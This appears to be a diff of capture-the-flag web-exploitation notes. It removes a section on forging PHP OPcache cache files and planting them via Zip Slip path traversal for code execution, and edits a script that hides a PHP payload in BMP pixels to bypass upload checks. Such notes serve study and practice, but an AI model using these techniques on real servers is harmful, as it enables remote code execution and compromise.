@@ -212,21 +212,6 @@ show_source("/tmp/_output.txt");
 
 **Key insight:** PHP's `disable_functions` only restricts PHP-level calls. External programs spawned by `mail()` run without PHP restrictions, and `LD_PRELOAD` lets you override any libc function in those external programs. The OPcache `.bin` file has no integrity check beyond `system_id` matching — replacing it with a crafted binary gives arbitrary PHP execution even when upload validation strips PHP content.
 
-> 修正 (distilled: dis2 easy_time, 2026-08-08): "no integrity check beyond `system_id` matching" 不准确。`opcache.file_cache` 会校验源脚本 mtime（时间戳存在 .bin 头部，约在偏移 0x40，可手工修补，但更稳的是生成前 `touch -d @<EPOCH>` 源文件）；且缓存 ABI 与 system_id 都绑定具体 PHP/Zend 构建，编译脚本绝对路径也必须一致。任何一项不匹配都会被**静默拒绝**（回退执行原源码，无报错）。
-
-**Variant (distilled: dis2 easy_time, 2026-08-08) — Zip Slip write + exact-image cache generation:**
-1. Find an oracle leaking the target script's mtime (a `date.php`-style endpoint, directory listing, ZIP timestamps in the attachment).
-2. Generate the cache inside the challenge's *exact* Docker image (pull the base image from its Dockerfile; a "close" PHP minor version has a different system_id and fails silently):
-   ```bash
-   docker build -t chall-local SOURCE_DIR
-   docker create --name cachegen chall-local bash -c 'touch -d @<EPOCH> /var/www/html/index.php && php -d opcache.enable_cli=1 /var/www/html/index.php'
-   docker cp payload.php cachegen:/var/www/html/index.php
-   docker start -a cachegen
-   docker cp cachegen:/tmp/. generated-cache/   # layout: <file_cache>/<SYSTEM_ID>/<abs script path>.bin
-   ```
-3. Write the `.bin` via Zip Slip (`../../../tmp/<SYSTEM_ID>/var/www/html/index.php.bin` style entry) or any arbitrary-file-write, then trigger the script via HTTP/SSRF.
-- **Pit (tooling):** Docker Desktop on Windows/WSL can present bind-mounted single files under `/mnt/c/...` as directories — use a throwaway container + `docker cp` instead. If `xxd` is missing, `strings`/`od` suffice to sanity-check the cache header.
-
 ---
 
 ## Wget GET Parameter Filename Trick for PHP Shell Upload (SECUINSIDE 2016)
@@ -381,10 +366,11 @@ pixel_offset = struct.unpack_from('<I', data, 10)[0]
 padded = pad(payload)
 index = pixel_offset
 for c in chunk(padded, 3):
-    data[index + 2] = ord(c[0])  # R -> B in BMP format (BGR order)
-    data[index + 1] = ord(c[1])  # G stays
-    data[index] = ord(c[2])      # B -> R in BMP format
-    index += 4  # skip alpha byte (if 32-bit BMP) or use 3 for 24-bit
+    data[index] = ord(c[0])  # keep payload byte order so <?php survives as one run
+    data[index + 1] = ord(c[1])
+    data[index + 2] = ord(c[2])
+    index += 3  # 24-bit BMP: 3 bytes per pixel, no padding byte
+assert payload.encode() in bytes(data)  # payload must survive as one contiguous run
 
 # Filename truncation exploit:
 # Server checks extension: must end with .JPG or .BMP
